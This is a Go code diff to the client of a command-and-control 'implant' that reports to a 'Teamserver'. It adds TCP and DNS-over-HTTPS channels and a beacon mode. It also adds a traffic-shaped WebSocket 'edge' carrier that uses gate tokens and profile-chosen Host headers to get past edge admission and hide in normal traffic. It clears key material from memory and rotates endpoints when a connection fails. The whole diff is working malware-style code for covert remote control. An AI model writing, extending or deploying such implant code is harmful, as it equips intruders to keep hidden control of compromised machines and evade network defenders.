@@ -11,9 +11,11 @@ import (
 	"io"
 	"net"
 	"net/http"
+	"net/url"
 	"os"
 	"sort"
 	"strings"
+	"sync"
 	"time"
 
 	"github.com/flynn/noise"
@@ -40,12 +42,15 @@ type endpointState struct {
 }
 
 type implantClient struct {
-	cfg        provision.ImplantConfig
-	http       *http.Client
-	ws         *wsClient
-	wsEndpoint string
-	static     noise.DHKey
-	peerStatic []byte
+	cfg         provision.ImplantConfig
+	http        *http.Client
+	ws          *wsClient
+	wsEndpoint  string
+	tcp         net.Conn
+	tcpEndpoint string
+	tcpMu       sync.Mutex
+	static      noise.DHKey
+	peerStatic  []byte
 	// previousPeerStatic retains the previous server static key during a
 	// rotation grace window. If a rekey handshake fails while the server has
 	// not yet adopted the new key, handshake() can fall back to it once.
@@ -57,6 +62,7 @@ type implantClient struct {
 	edgeKey        []byte
 	profile        *shaping.Profile
 	profileVersion uint32
+	beacon         bool
 
 	send        *noise.CipherState
 	recv        *noise.CipherState
@@ -72,14 +78,15 @@ type implantClient struct {
 	bytesSinceRekey uint64
 	sleepSec        uint32
 	jitterPct       uint32
+	longTailPct     uint32
 	workWindow      string
 	window          *hbpolicy.Window
 	// serverKeyEpoch is the Teamserver static Noise key epoch currently used
 	// by peerStatic. coldRootPubKey verifies ServerKeyUpdate control frames;
 	// rejectedServerKeyEpoch suppresses duplicate warnings for a bad epoch.
-	serverKeyEpoch          uint32
-	coldRootPubKey          ed25519.PublicKey
-	rejectedServerKeyEpoch  uint32
+	serverKeyEpoch         uint32
+	coldRootPubKey         ed25519.PublicKey
+	rejectedServerKeyEpoch uint32
 }
 
 func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
@@ -130,6 +137,10 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 					tr = "smb"
 				case strings.HasPrefix(lower, "ws://"), strings.HasPrefix(lower, "wss://"):
 					tr = "ws"
+				case strings.HasPrefix(lower, "tcp://"):
+					tr = "tcp"
+				case strings.HasPrefix(lower, "doh://"), strings.HasPrefix(lower, "dohs://"), strings.HasPrefix(lower, "doh+http://"):
+					tr = "doh"
 				}
 			}
 			if tr == "smb" || tr == "pipe" {
@@ -163,6 +174,10 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 			transport = "smb"
 		case strings.HasPrefix(lowerURL, "ws://") || strings.HasPrefix(lowerURL, "wss://"):
 			transport = "ws"
+		case strings.HasPrefix(lowerURL, "tcp://"):
+			transport = "tcp"
+		case strings.HasPrefix(lowerURL, "doh://") || strings.HasPrefix(lowerURL, "dohs://") || strings.HasPrefix(lowerURL, "doh+http://"):
+			transport = "doh"
 		}
 		urlStr := strings.TrimRight(cfg.ServerURL, "/")
 		if pipeName != "" {
@@ -198,6 +213,30 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 		c.profile = &p.Spec
 		c.profileVersion = p.Version
 	}
+	if cfg.Beacon != nil {
+		key, err := cfg.Beacon.GateKeyBytes()
+		if err != nil {
+			return nil, err
+		}
+		c.edgeKey = key
+		p := cfg.Beacon.Spec
+		if err := p.Normalize(); err != nil {
+			return nil, fmt.Errorf("implant: beacon profile: %w", err)
+		}
+		c.profile = &p
+		c.profileVersion = cfg.Beacon.Version
+		if c.profileVersion == 0 {
+			c.profileVersion = 1
+		}
+		c.beacon = true
+	}
+	// Drop key-bearing fields from the in-memory config now that the derived
+	// static key, peer keys and profile/gate key have been copied out.
+	c.cfg.PrivateKey = ""
+	c.cfg.ServerPublicKey = ""
+	c.cfg.ColdRootPublicKey = ""
+	c.cfg.Edge = nil
+	c.cfg.Beacon = nil
 	return c, nil
 }
 
@@ -259,6 +298,7 @@ func (c *implantClient) resetTransport() {
 		c.ws = nil
 		c.wsEndpoint = ""
 	}
+	c.closeTCP()
 	c.send, c.recv = nil, nil
 	c.sessionID, c.transportID = "", ""
 	c.sendSeq, c.lastRecvSeq = 0, 0
@@ -300,8 +340,31 @@ func (c *implantClient) postRaw(ctx context.Context, method, urlStr, host string
 
 func (c *implantClient) post(ctx context.Context, path string, body []byte, header map[string]string, transportID string) ([]byte, int, error) {
 	ep := c.currentEndpoint()
-	isWS := ep.Transport == "ws" || ((strings.HasPrefix(strings.ToLower(ep.URL), "ws://") || strings.HasPrefix(strings.ToLower(ep.URL), "wss://")) && (ep.Transport == "" || ep.Transport == "ws"))
-	edgeMode := c.profile != nil && (ep.Transport == "" || ep.Transport == "edge")
+	lowerURL := strings.ToLower(ep.URL)
+	tr := strings.ToLower(strings.TrimSpace(ep.Transport))
+	urlIsWS := strings.HasPrefix(lowerURL, "ws://") || strings.HasPrefix(lowerURL, "wss://")
+	urlIsTCP := strings.HasPrefix(lowerURL, "tcp://")
+	urlIsDoH := strings.HasPrefix(lowerURL, "doh://") || strings.HasPrefix(lowerURL, "dohs://") || strings.HasPrefix(lowerURL, "doh+http://")
+	if tr == "tcp" || (tr == "" && urlIsTCP) {
+		return c.postTCP(ctx, ep, body, transportID)
+	}
+	if tr == "doh" || tr == "dohs" || (tr == "" && urlIsDoH) {
+		return c.postDoH(ctx, ep, body, transportID)
+	}
+	if c.beacon {
+		if tr == "ws" || tr == "wss" || urlIsWS {
+			return c.postBeaconWS(ctx, ep, body, transportID)
+		}
+		return c.postBeaconHTTP(ctx, ep, body, transportID, header)
+	}
+	edgeWS := c.profile != nil && (ep.Transport == "ws" || ep.Transport == "wss" || ep.Transport == "edge-ws" ||
+		(urlIsWS && (ep.Transport == "" || ep.Transport == "edge")))
+	edgeMode := c.profile != nil && !edgeWS && (ep.Transport == "" || ep.Transport == "edge")
+	isWS := ep.Transport == "ws" || ep.Transport == "wss" ||
+		(urlIsWS && (ep.Transport == "" || ep.Transport == "ws" || ep.Transport == "wss"))
+	if edgeWS {
+		return c.postEdgeWS(ctx, ep, body, transportID)
+	}
 	if isWS && !edgeMode {
 		return c.postWS(ctx, ep, body, transportID)
 	}
@@ -401,6 +464,127 @@ func (c *implantClient) postWS(ctx context.Context, ep endpointState, body []byt
 	if status != http.StatusOK {
 		// Do not leave a half-dead WS socket cached after an application
 		// rejection; close it so the next exchange re-dials cleanly.
+		c.ws.close()
+		c.ws = nil
+		c.wsEndpoint = ""
+		return []byte(errMsg), status, nil
+	}
+	return out, http.StatusOK, nil
+}
+
+// edgeWSBaseURL resolves the public WS upgrade URL for an edge endpoint from
+// the configured L1 shaping profile. The profile must accept GET on Paths[0].
+func (c *implantClient) edgeWSBaseURL(ep endpointState) (string, error) {
+	if c.profile == nil {
+		return "", errors.New("implant: edge ws requires a shaping profile")
+	}
+	if !c.profile.MethodAllowed(http.MethodGet) {
+		return "", errors.New("implant: edge ws profile does not allow GET")
+	}
+	if len(c.profile.Paths) == 0 {
+		return "", errors.New("implant: edge ws profile has no paths")
+	}
+	return strings.TrimRight(ep.URL, "/") + c.profile.Paths[0], nil
+}
+
+// dialEdgeWS opens the shaped L1 WebSocket upgrade. The L1 gate token is
+// attached in the configured header or query location and the Host header
+// follows the profile so edge admission accepts the upgrade.
+func (c *implantClient) dialEdgeWS(ctx context.Context, wsBase string) (*wsClient, int, error) {
+	token, _, err := shaping.GenerateGateToken(*c.profile, c.edgeKey, c.cfg.ListenerID, c.profileVersion, time.Now().UTC())
+	if err != nil {
+		return nil, 0, fmt.Errorf("implant: edge ws gate token: %w", err)
+	}
+	headers := map[string]string{}
+	if host := c.profile.DefaultRequestHost(); host != "" {
+		headers["Host"] = host
+	}
+	dialURL := wsBase
+	if c.profile.Gate.TokenIn == shaping.TokenInQuery {
+		sep := "?"
+		if strings.Contains(dialURL, "?") {
+			sep = "&"
+		}
+		dialURL += sep + url.QueryEscape(c.profile.Gate.TokenParam) + "=" + url.QueryEscape(token)
+	} else {
+		headers[c.profile.Gate.TokenHeader] = token
+	}
+	return wsDial(ctx, dialURL, headers)
+}
+
+// postEdgeWS carries /v1/ws action frames over an L1-shaped WebSocket edge
+// carrier. Each message body is a standard gateway WS frame (0x01 handshake or
+// 0x02 poll+transportID+SealedEnvelope), wrapped in the shaping profile's
+// JSON envelope; the edge unwraps it, forwards Path=/v1/ws with
+// X-CS-WS-Action, and shapes the gateway reply back.
+func (c *implantClient) postEdgeWS(ctx context.Context, ep endpointState, body []byte, transportID string) ([]byte, int, error) {
+	if err := ctx.Err(); err != nil {
+		return nil, 0, err
+	}
+	wsBase, err := c.edgeWSBaseURL(ep)
+	if err != nil {
+		c.rotateEndpoint()
+		return nil, 0, err
+	}
+	cacheKey := wsBase + "|" + c.profile.DefaultRequestHost()
+	if c.ws == nil || c.wsEndpoint != cacheKey {
+		if c.ws != nil {
+			c.ws.close()
+			c.ws = nil
+		}
+		dialCtx, cancel := context.WithTimeout(ctx, 15*time.Second)
+		defer cancel()
+		wsConn, status, derr := c.dialEdgeWS(dialCtx, wsBase)
+		if derr != nil {
+			c.rotateEndpoint()
+			return nil, status, fmt.Errorf("implant: edge ws dial %s: %w", wsBase, derr)
+		}
+		c.ws = wsConn
+		c.wsEndpoint = cacheKey
+	}
+	var frame []byte
+	if transportID == "" {
+		frame = make([]byte, 1+len(body))
+		frame[0] = 1
+		copy(frame[1:], body)
+	} else {
+		tid := []byte(transportID)
+		frame = make([]byte, 3+len(tid)+len(body))
+		frame[0] = 2
+		frame[1] = byte(len(tid) >> 8)
+		frame[2] = byte(len(tid))
+		copy(frame[3:], tid)
+		copy(frame[3+len(tid):], body)
+	}
+	shaped, err := shaping.EncodeRequest(*c.profile, c.edgeKey, c.cfg.ListenerID, c.profileVersion, frame, time.Now().UTC())
+	if err != nil {
+		return nil, 0, err
+	}
+	raw, err := c.ws.exchangeRaw(shaped.Body)
+	if err != nil {
+		c.ws.close()
+		c.ws = nil
+		c.wsEndpoint = ""
+		c.rotateEndpoint()
+		return nil, 0, fmt.Errorf("implant: edge ws exchange: %w", err)
+	}
+	decoded, err := shaping.DecodeResponsePayload(*c.profile, raw)
+	if err != nil {
+		c.ws.close()
+		c.ws = nil
+		c.wsEndpoint = ""
+		c.rotateEndpoint()
+		return nil, 0, fmt.Errorf("implant: invalid shaped ws response: %w", err)
+	}
+	out, status, errMsg, err := decodeWSGatewayReply(decoded)
+	if err != nil {
+		c.ws.close()
+		c.ws = nil
+		c.wsEndpoint = ""
+		c.rotateEndpoint()
+		return nil, 0, fmt.Errorf("implant: edge ws reply: %w", err)
+	}
+	if status != http.StatusOK {
 		c.ws.close()
 		c.ws = nil
 		c.wsEndpoint = ""
